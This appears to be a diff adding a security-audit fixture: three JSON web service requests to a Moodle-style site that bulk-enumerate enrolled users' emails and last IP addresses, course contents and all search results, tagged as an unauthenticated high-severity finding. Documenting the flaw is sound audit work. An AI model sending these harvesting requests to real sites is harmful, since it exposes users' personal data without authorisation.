@@ -1,0 +1,5 @@
+[{"index":0,"methodname":"core_enrol_get_enrolled_users","args":{"courseid":1,"options":[{"name":"userfields","value":"id,username,firstname,lastname,email,lastip,description"}],"limitnum":5000,"sortby":"firstname"}}]
+[{"index":0,"methodname":"core_course_get_contents","args":{"courseid":1,"options":[{"name":"excludemodules","value":false}]}}]
+[{"index":0,"methodname":"core_search_get_relevant_results","args":{"query":"*","filters":{"title":"%"},"perpage":1000}}]
+{"audit":"unauthenticated_internal_service","severity":"high","ref":"OWASP_A05"}
+{"note":"service_responds_without_auth"}
